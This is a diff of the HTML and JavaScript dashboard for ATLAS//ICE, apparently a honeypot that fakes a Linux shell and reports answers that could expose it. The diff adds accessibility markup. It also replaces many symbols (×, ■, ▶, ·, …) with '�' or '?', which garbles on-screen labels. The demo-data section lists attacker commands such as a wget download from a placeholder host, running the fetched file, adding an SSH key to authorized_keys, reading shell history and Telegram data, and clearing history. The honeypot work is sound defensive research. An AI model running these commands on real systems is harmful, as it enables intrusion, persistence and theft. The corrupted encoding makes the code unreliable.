@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>ATLAS//ICE — Cover deck</title>
+<title>ATLAS//ICE - Cover deck</title>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link href="https://fonts.googleapis.com/css2?family=Chakra+Petch:wght@500;700&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
 <style>
@@ -34,7 +34,7 @@ body{counter-reset:sec}
 .box.box>h2,.box.box>.sub>h2{font-size:16px;line-height:1;text-shadow:none!important}
 .box.box>h2::after,.box.box>.sub>h2::after{content:"";margin:0 -14px 0 auto;flex:0 1 124px;min-width:0;align-self:stretch;background:linear-gradient(90deg,#07060b 0 4px,var(--accent) 4px 10px,#07060b 10px 14px,#0000 14px),repeating-linear-gradient(135deg,#07060b 0 8px,#0000 8px 16px)}
 .box.box:has(>h2,>.sub),.rv.in .box.box:has(>h2,>.sub){border-color:var(--accent)}
-.box h2::before{counter-increment:sec;content:"■ //" counter(sec,decimal-leading-zero) " ";font:600 13px "JetBrains Mono",monospace;color:var(--on-accent);margin-right:4px}
+.box h2::before{counter-increment:sec;content:"� //" counter(sec,decimal-leading-zero) " ";font:600 13px "JetBrains Mono",monospace;color:var(--on-accent);margin-right:4px}
 .box h2 em{flex:none;font-style:normal}
 @supports (corner-shape:bevel){
   .k,.read{border-radius:0 0 var(--cut-m) 0;corner-shape:bevel}.read{border-radius:0 0 var(--cut-xs) 0}
@@ -137,7 +137,7 @@ canvas.chart{display:block;width:100%}
 .soon{display:grid;grid-template-columns:auto minmax(0,1fr);gap:10px 20px;margin:0;font-size:15px}.soon dt{font-weight:700}.soon dd{margin:0;color:var(--dim)}
 #copy{font:700 14px/20px "Chakra Petch",sans-serif;color:var(--ink)}
 .held{margin-top:14px}.held summary{cursor:pointer;min-height:var(--control-md);display:flex;align-items:center;gap:8px;color:var(--green);font:600 13px "JetBrains Mono",monospace}
-.held summary::before{content:"▸"}.held[open] summary::before{content:"▾"}
+.held summary::before{content:"?"}.held[open] summary::before{content:"?"}
 .q{margin-top:14px}.q .l{display:flex;justify-content:space-between;gap:12px;align-items:baseline}.q .l b{font-size:16px}
 .q .l span{font:12px "JetBrains Mono",monospace;color:var(--dim);white-space:nowrap}
 .q .bar{display:flex;gap:2px;height:12px;margin:6px 0 4px;background:var(--track)}.q .bar i{flex:var(--n)}
@@ -159,15 +159,21 @@ body.fx-bloom .k>div,body.fx-bloom .big{text-shadow:0 0 12px currentColor,0 0 28
 @media (prefers-reduced-motion:reduce){#fxgrid{animation:none}}
 /* end effects */
 </style>
+
+<style>
+.skip-link{position:fixed;left:8px;top:8px;z-index:10000;transform:translateY(calc(-100% - 12px));padding:10px 14px;background:#07060b;color:#f6ff3a;border:2px solid #f6ff3a;font:700 14px/1.3 system-ui,sans-serif;text-decoration:none}
+.skip-link:focus{transform:none}
+</style>
 </head>
 <body>
+<a class="skip-link" href="#main-content">Skip to main content</a>
 <header><div class="wrap">
   <div>
     <div class="deck">Cover deck</div>
     <h1 class="logo glitch"><b>ATLAS</b><span>//ICE</span></h1>
   </div>
   <div class="me">
-    <div class="status"><i class="dot" id="dot"></i><span id="stat">Connecting to node…</span></div>
+    <div class="status"><i class="dot" id="dot"></i><span id="stat">Connecting to node.</span></div>
   </div>
   <nav class="decks" aria-label="Pages">
     <a href="index.html">Main<span>deck</span></a>
@@ -181,13 +187,14 @@ body.fx-bloom .k>div,body.fx-bloom .big{text-shadow:0 0 12px currentColor,0 0 28
   </nav>
 </div></header>
 
+<main id="main-content" tabindex="-1">
 <section class="wrap" id="hero">
-  <div class="sys" id="sys" role="status"><b id="sysT">Checking the cover…</b><ul id="sysL"></ul><span class="facts" id="facts"></span></div>
+  <div class="sys" id="sys" role="status"><b id="sysT">Checking the cover.</b><ul id="sysL"></ul><span class="facts" id="facts"></span></div>
   <div class="brief" id="brief" hidden>
     <div class="tools"><button type="button" class="pick" id="copy">Copy briefing</button><span class="small" id="copied" role="status">Copies the findings of this page as text, to give to the person or the AI that improves the traps.</span></div>
     <details id="briefBox" hidden><summary>Read the briefing</summary><textarea id="briefText" readonly rows="16" spellcheck="false" aria-label="Briefing"></textarea></details>
   </div>
-  <p class="note" id="note" style="margin:10px 2px 0">The fake shell only works while attackers believe it is a real server. This page looks for answers that could give it away. If the line above says “Cover holds”, there is nothing to do. The rest of the page is background.</p>
+  <p class="note" id="note" style="margin:10px 2px 0">The fake shell only works while attackers believe it is a real server. This page looks for answers that could give it away. If the line above says "Cover holds", there is nothing to do. The rest of the page is background.</p>
 </section>
 
 <section class="wrap" id="quiet" hidden><div class="box">
@@ -203,19 +210,19 @@ body.fx-bloom .k>div,body.fx-bloom .big{text-shadow:0 0 12px currentColor,0 0 28
 <div id="decks" hidden>
 <section class="wrap"><div class="grid">
   <div class="box g12 scanline">
-    <div class="sub"><h2>Polygraph</h2><span class="small">What attackers type after getting in, and when. Time runs from left to right, starting at the first command. Each row is a command, and it gets brighter where more visits typed it at that moment. A red × is a wrong answer from us. For information only.</span></div>
+    <div class="sub"><h2>Polygraph</h2><span class="small">What attackers type after getting in, and when. Time runs from left to right, starting at the first command. Each row is a command, and it gets brighter where more visits typed it at that moment. A red � is a wrong answer from us. For information only.</span></div>
     <div class="tools" id="tools" role="group" aria-label="Program"></div>
     <div class="cwrap"><canvas class="chart" id="spec" tabindex="0" role="img"></canvas><div class="read" id="read"></div></div>
-    <div class="legend"><span>1<span class="ramp"></span>most</span><span id="gh" hidden><i style="color:var(--line-control);background:var(--line-control);box-shadow:none"></i>other visits</span><span><b style="color:var(--red)">×</b> wrong answer from us</span><span><i style="color:var(--violet);background:var(--violet)"></i>visits not yet at their last command</span></div>
+    <div class="legend"><span>1<span class="ramp"></span>most</span><span id="gh" hidden><i style="color:var(--line-control);background:var(--line-control);box-shadow:none"></i>other visits</span><span><b style="color:var(--red)">�</b> wrong answer from us</span><span><i style="color:var(--violet);background:var(--violet)"></i>visits not yet at their last command</span></div>
     <p class="say" id="say"></p>
-    <div class="dayT">Day by day: <span style="color:var(--accent)">visits</span> and <span style="color:var(--red)">× wrong answers</span></div>
+    <div class="dayT">Day by day: <span style="color:var(--accent)">visits</span> and <span style="color:var(--red)">� wrong answers</span></div>
     <canvas class="chart" id="days" role="img"></canvas>
   </div>
 </div></section>
 
 <section class="wrap"><div class="grid">
   <div class="box g7">
-    <div class="sub"><h2>Cracks</h2><span class="small">A crack is an answer a real Linux server would never give. These are from the last 30 days. “Open” means it still happens: update ATLAS//ICE, and if it stays open, please report it on GitHub.</span></div>
+    <div class="sub"><h2>Cracks</h2><span class="small">A crack is an answer a real Linux server would never give. These are from the last 30 days. "Open" means it still happens: update ATLAS//ICE, and if it stays open, please report it on GitHub.</span></div>
     <div id="cracks"></div>
   </div>
   <div class="box g5">
@@ -244,7 +251,8 @@ body.fx-bloom .k>div,body.fx-bloom .big{text-shadow:0 0 12px currentColor,0 0 28
 </div></section>
 </div>
 
-<footer class="wrap"><div class="credit mono" id="credit" hidden>ATLAS//ICE cover deck · simulated data · real numbers appear on a live node</div></footer>
+</main>
+<footer class="wrap"><div class="credit mono" id="credit" hidden>ATLAS//ICE cover deck � simulated data � real numbers appear on a live node</div></footer>
 
 <script>
 'use strict';
@@ -335,7 +343,7 @@ const sum=a=>a.reduce((x,y)=>x+y,0);
 const put=(id,html)=>{const e=$(id);if(e._html!==html){e._html=html;e.innerHTML=html}};
 const label=(id,t)=>$(id).setAttribute('aria-label',t);
 const nothing=t=>`<div class="empty">${t}</div>`;
-const short=(s,n)=>s.length>n?s.slice(0,n-1)+'…':s;
+const short=(s,n)=>s.length>n?s.slice(0,n-1)+'.':s;
 
 const SHOW={open:['Open','red'],waiting:['Waiting','amber'],held:['Mended','green']};
 const drawSys=()=>{
@@ -343,7 +351,7 @@ const drawSys=()=>{
   $('sys').style.setProperty('--c',`var(--${c})`);
   $('sysT').textContent=S.state==='open'?many(S.open,'crack')+' in the cover':S.state==='holds'?'Cover holds: nothing to do':'Nobody has tested it yet';
   put('sysL',[...new Set(S.cracks.filter(k=>k.state==='open').map(k=>short(k.cmd,34)))].slice(0,6).map(t=>`<li>${esc(t)}</li>`).join(''));
-  put('facts',`${S.waiting?`<i>${num(S.waiting)}</i> not asked again since the update · `:''}<i>${num(S.visits)}</i> ${S.visits===1?'visit':'visits'} · <i>${num(S.addr)}</i> ${S.addr===1?'address':'addresses'} · <i>${S.days.length}</i> days`);
+  put('facts',`${S.waiting?`<i>${num(S.waiting)}</i> not asked again since the update � `:''}<i>${num(S.visits)}</i> ${S.visits===1?'visit':'visits'} � <i>${num(S.addr)}</i> ${S.addr===1?'address':'addresses'} � <i>${S.days.length}</i> days`);
 };
 /* ---------- the spectrogram ---------- */
 const FAM={who:['Who are you','Identity'],hw:['Hardware','Hardware'],test:['Trap tests','Tests'],rivals:['Rivals','Rivals'],loot:['Loot','Loot'],get:['Download','Download'],stay:['Stay in','Stay in'],wipe:['Wipe traces','Wipe'],rest:['The rest','The rest']};
@@ -399,7 +407,7 @@ const drawSpec=()=>{
 const showRead=()=>{
   const r=$('read');if(!HOV){r.style.opacity=0;return}
   const v=M.m[HOV.k][HOV.x],b=M.bad[HOV.k][HOV.x];
-  r.textContent=`${short(rowName(HOV.k),L.w<600?30:60)}\n${when(HOV.x)}\ntyped ${v}×${b?`, ${b}× answered wrong`:''}\n${M.left[HOV.x]} of ${many(M.vs,'visit')} still typing`;r.style.opacity=1;
+  r.textContent=`${short(rowName(HOV.k),L.w<600?30:60)}\n${when(HOV.x)}\ntyped ${v}�${b?`, ${b}� answered wrong`:''}\n${M.left[HOV.x]} of ${many(M.vs,'visit')} still typing`;r.style.opacity=1;
   const X=L.x0+HOV.x*L.cw,Y=L.at[HOV.k],W=r.offsetWidth,H=r.offsetHeight;
   r.style.left=Math.max(0,Math.min(L.w-W,X+W+24>L.w?X-W-14:X+16))+'px';r.style.top=(Y+H+24>L.h?Y-H-12:Y+18)+'px';
 };
@@ -419,7 +427,7 @@ spec.addEventListener('keydown',e=>{
   const d={ArrowLeft:[-1,0],ArrowRight:[1,0],ArrowUp:[0,-1],ArrowDown:[0,1]}[e.key];if(!d||!M||!L.at)return;e.preventDefault();
   const h=HOV||{k:0,x:0};point(HOV?{x:Math.max(0,Math.min(M.n-1,h.x+d[0])),k:Math.max(0,Math.min(L.at.length-1,h.k+d[1]))}:h);
 });
-const stopSound=()=>{if(!AC)return;cancelAnimationFrame(RAF);AC.close();AC=null;HEAD=1;$('play').textContent='▶ Listen';$('play').setAttribute('aria-pressed','false');drawSpec()};
+const stopSound=()=>{if(!AC)return;cancelAnimationFrame(RAF);AC.close();AC=null;HEAD=1;$('play').textContent='? Listen';$('play').setAttribute('aria-pressed','false');drawSpec()};
 // the playhead crosses the chart: silent when a program is picked, with a note per lit row on Listen
 const sweep=(ms,sound)=>{
   cancelAnimationFrame(RAF);const t0=performance.now();let last=-1;
@@ -445,19 +453,19 @@ $('tools').addEventListener('click',e=>{
   const b=e.target.closest('button');if(!b)return;
   if(b.id!=='play')return pick(b.dataset.p==='all'?null:keyOf(S.programs[b.dataset.p]));
   if(AC)return stopSound();
-  AC=new(window.AudioContext||window.webkitAudioContext)();b.textContent='■ Stop';b.setAttribute('aria-pressed','true');sweep(6500,true);
+  AC=new(window.AudioContext||window.webkitAudioContext)();b.textContent='� Stop';b.setAttribute('aria-pressed','true');sweep(6500,true);
 });
 const drawDays=()=>{
   const D=S.days,[g,w,h]=fit($('days')),s=w/D.length,mx=Math.max(1,...D.map(d=>d.visits)),every=Math.ceil(58/s);g.textAlign='center';
   D.forEach((d,i)=>{const x=i*s+3,c=x+s/2-3,n=d.visits?Math.max(1,Math.round(d.visits/mx*12)):0;
     for(let j=0;j<12;j++){g.fillStyle=j<n?j===n-1?tok('ink'):tok('accent'):tok('track');g.fillRect(x,62-j*4,Math.max(1,s-6),3)}
-    if(d.wrong){g.fillStyle=tok('red');g.font=`700 ${s<34?10:13}px "JetBrains Mono",monospace`;g.fillText((s<34?'':'×')+d.wrong,c,11)}
+    if(d.wrong){g.fillStyle=tok('red');g.font=`700 ${s<34?10:13}px "JetBrains Mono",monospace`;g.fillText((s<34?'':'�')+d.wrong,c,11)}
     if((D.length-1-i)%every===0){g.fillStyle=tok('dim');g.font='12px "JetBrains Mono",monospace';g.textAlign=i===D.length-1?'right':'center';g.fillText(dayName(d.day),i===D.length-1?w:c,h-10);g.textAlign='center'}});
   label('days',D.map(d=>`${dayName(d.day)}: ${many(d.visits,'visit')}, ${many(d.wrong,'wrong answer')}`).join('. '));
 };
 const drawPoly=()=>{
   drawDays();
-  const html=`<button class="pick" data-p="all">All visits <b>${num(S.visits)}</b></button>`+S.programs.map((g,i)=>`<button class="pick" data-p="${i}">${nameOf(g)} <b>${num(g.visits.length)}</b></button>`).join('')+'<button class="pick play" id="play">▶ Listen</button>';
+  const html=`<button class="pick" data-p="all">All visits <b>${num(S.visits)}</b></button>`+S.programs.map((g,i)=>`<button class="pick" data-p="${i}">${nameOf(g)} <b>${num(g.visits.length)}</b></button>`).join('')+'<button class="pick play" id="play">? Listen</button>';
   if(AC)return; // the new data waits for the end of the sound
   put('tools',html);build();
   if(HOV&&(HOV.k>=S.print.rows.length||HOV.x>=M.n))HOV=null;
@@ -480,7 +488,7 @@ const drawWalk=()=>{
   const G=S.programs,sv=$('walk');
   if(!G.length){sv.setAttribute('viewBox','0 0 660 60');put('walk','<text x="0" y="30">No program has come four times yet.</text>');label('walk','No data yet');return}
   const W=wide(sv),sm=W<560,L=sm?8:190,RH=sm?84:56,H=G.length*RH+12,X=r=>L+Math.min(r,3)*(W-L-(sm?8:44))/3;sv.setAttribute('viewBox',`0 0 ${W} ${H+34}`);
-  let h=[[0,'0'],[.5,'half'],[1,'usual'],[2,'2×'],[3,'3× or more']].map(([r,t])=>`<path d="M${X(r)} 10V${H}" stroke="var(--${r===1?'line-control':'line'})"/><text x="${X(r)}" y="${H+22}" text-anchor="${sm&&!r?'start':sm&&r===3?'end':'middle'}">${t}</text>`).join('');
+  let h=[[0,'0'],[.5,'half'],[1,'usual'],[2,'2�'],[3,'3� or more']].map(([r,t])=>`<path d="M${X(r)} 10V${H}" stroke="var(--${r===1?'line-control':'line'})"/><text x="${X(r)}" y="${H+22}" text-anchor="${sm&&!r?'start':sm&&r===3?'end':'middle'}">${t}</text>`).join('');
   G.forEach((g,i)=>{
     const top=i*RH+(sm?22:40),y=top+(sm?34:0),seen={};h+=`<text class="v" x="0" y="${top}">${nameOf(g)}<title>${esc(g.open)}</title></text><text x="${sm?W:0}" y="${sm?top:y+16}"${sm?' text-anchor="end"':''}>usually ${many(Math.round(g.usual),'command')}</text>`;
     g.visits.forEach(([d,l])=>{const r=l/g.usual,k=Math.round(X(r)/8),c=seen[k]=(seen[k]||0)+1,o=Math.max(-24,Math.min(24,(c%2?-1:1)*Math.floor(c/2)*4.6));
@@ -536,8 +544,8 @@ const poll=async()=>{
     const s=await r.json();LAST=Date.now();link(true,'LIVE');decks(true,true);$('brief').hidden=s.state==='quiet';got(s);
   }catch(e){
     // a monitor must never show made-up or old numbers as if they were live
-    if(e==='demo'||location.protocol==='file:'){DEMO=true;decks(true,false);link(true,'Demo mode · no node connected');$('note').textContent='Simulated data generated in the page: install ATLAS//ICE on your server to see how the real cover holds.';$('credit').hidden=false;got(demo())}
-    else{link(false,LAST?`Signal lost · last reading ${span((Date.now()-LAST)/1000)} ago`:'No answer from the node · retrying');
+    if(e==='demo'||location.protocol==='file:'){DEMO=true;decks(true,false);link(true,'Demo mode � no node connected');$('note').textContent='Simulated data generated in the page: install ATLAS//ICE on your server to see how the real cover holds.';$('credit').hidden=false;got(demo())}
+    else{link(false,LAST?`Signal lost � last reading ${span((Date.now()-LAST)/1000)} ago`:'No answer from the node � retrying');
       $('sys').style.setProperty('--c',RD);$('sysT').textContent=LAST?'Signal lost: these numbers are old':'No answer from the node'}
   }
 };
@@ -551,7 +559,7 @@ const demo=()=>{
   const days=Array.from({length:N},(_,i)=>({day:new Date((now-(N-1-i)*86400)*1000).toISOString().slice(0,10),visits:6+(r()*24|0),wrong:i<N-5&&r()<.8?1+r()*11|0:0}));
   const prog=(name,open,usual,n,addr,k)=>{const visits=Array.from({length:n},()=>[r()*N|0,r()<k?Math.max(1,usual*.3|0):r()<.08?usual*2.4|0:Math.round(usual*(.8+r()*.4))]).sort((a,b)=>a[0]-b[0]);return{name,open,usual,addr,visits,short:visits.filter(v=>v[1]<usual/2).length,long:0}};
   // every program types its rows in order, at its own pace
-  const rows=[['who','uname -a'],['who','uname -s -v -n -r -m'],['who','cat /etc/os-release'],['who','uptime'],['hw','cat /proc/cpuinfo'],['hw','free -m'],['hw','nproc'],['hw','lspci'],['test','/ip cloud print'],['test','echo Hi | cat -n'],['test','systemd-detect-virt'],['test','wc -c < /proc/meminfo'],['test','stat -c %s /bin/ls'],['rivals',"grep '[Mm]iner'"],['rivals','ps -ef'],['rivals','crontab -l'],['loot','ls -la ~/.local/share/TelegramDesktop/tdata'],['loot','cat ~/.bash_history'],['get','wget http://<ip>/k'],['get','chmod +x k'],['get','./k'],['stay','chattr -ia .ssh'],['stay','mkdir .ssh'],['stay','echo "ssh-rsa … >> .ssh/authorized_keys'],['wipe','unset HISTFILE'],['wipe','history -c'],['rest','']].map(([fam,cmd])=>({fam,cmd}));
+  const rows=[['who','uname -a'],['who','uname -s -v -n -r -m'],['who','cat /etc/os-release'],['who','uptime'],['hw','cat /proc/cpuinfo'],['hw','free -m'],['hw','nproc'],['hw','lspci'],['test','/ip cloud print'],['test','echo Hi | cat -n'],['test','systemd-detect-virt'],['test','wc -c < /proc/meminfo'],['test','stat -c %s /bin/ls'],['rivals',"grep '[Mm]iner'"],['rivals','ps -ef'],['rivals','crontab -l'],['loot','ls -la ~/.local/share/TelegramDesktop/tdata'],['loot','cat ~/.bash_history'],['get','wget http://<ip>/k'],['get','chmod +x k'],['get','./k'],['stay','chattr -ia .ssh'],['stay','mkdir .ssh'],['stay','echo "ssh-rsa . >> .ssh/authorized_keys'],['wipe','unset HISTFILE'],['wipe','history -c'],['rest','']].map(([fam,cmd])=>({fam,cmd}));
   const edges=[...Array(20).keys(),20,22,24,26,28,30,35,40,45,50,55,60,70,80,90,100,110,120,150,180,210,240,270,300,360,420,480,540,600],col=t=>{let i=0;while(edges[i+1]<=t)i++;return i};
   const mk=()=>({m:new Map(),left:edges.map(()=>0)}),end=l=>({left:l.left,cells:[...l.m].map(([k,v])=>[k/100|0,k%100,...v]).sort((a,b)=>a[0]-b[0]||a[1]-b[1])}),all=mk();
   const type=(ls,steps,gap)=>{const v=gap*(.6+r()*.9);let t=0;steps.forEach(k=>{t+=v*(.5+r());const x=col(t|0),bad=(k===11||k===12)&&r()<.5?1:0;ls.forEach(l=>{const c=l.m.get(k*100+x)||[0,0];l.m.set(k*100+x,[c[0]+1,c[1]+bad])})});ls.forEach(l=>{for(let i=0;i<=col(t|0);i++)l.left[i]++})};
@@ -568,3 +576,4 @@ tick();setInterval(tick,30000);
 </script>
 </body>
 </html>
+
